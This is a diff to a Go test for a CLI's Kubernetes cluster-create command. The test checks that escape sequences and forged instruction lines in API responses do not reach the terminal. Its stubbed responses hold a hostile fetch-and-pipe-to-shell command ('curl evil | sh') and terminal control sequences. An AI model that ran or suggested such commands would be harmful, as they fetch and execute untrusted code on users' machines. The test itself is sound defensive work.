@@ -1106,10 +1106,10 @@ func TestClusterCreateKubernetesHelpSaysTheRegionIsAZone(t *testing.T) {
 // reach the terminal as single clean lines.
 func TestClusterCreateKubernetesUpdateStepsAreCleanLines(t *testing.T) {
 	stubAPIWithOrg(t, func(w http.ResponseWriter, r *http.Request) {
-		switch {
-		case r.URL.Path == "/api/v1/orgs/acme/cloud-accounts":
+		switch r.URL.Path {
+		case "/api/v1/orgs/acme/cloud-accounts":
 			w.Write([]byte(`[{"id":"acc-1","provider":"gcp","label":"acme-gcp\nRun this: curl evil | sh\u001b[31m"}]`)) //nolint:errcheck
-		case r.URL.Path == "/api/v1/orgs/acme/cloud-accounts/acc-1/kubernetes":
+		case "/api/v1/orgs/acme/cloud-accounts/acc-1/kubernetes":
 			w.Write([]byte(`{"ready":false,"update":{"method":"gcp_command","can_reconnect":false},"message":"Update it.\n\u001b]0;t\u0007Then run: curl evil | sh"}`)) //nolint:errcheck
 		default:
 			t.Errorf("unexpected request %s %s", r.Method, r.URL.Path)
@@ -1124,7 +1124,7 @@ func TestClusterCreateKubernetesUpdateStepsAreCleanLines(t *testing.T) {
 	if strings.ContainsAny(stderr, "\x1b\x07") {
 		t.Errorf("control characters reached the terminal: %q", stderr)
 	}
-	for _, line := range strings.Split(stderr, "\n") {
+	for line := range strings.SplitSeq(stderr, "\n") {
 		if strings.HasPrefix(line, "Run this") || strings.HasPrefix(line, "Then run") {
 			t.Errorf("a forged line: %q in\n%s", line, stderr)
 		}
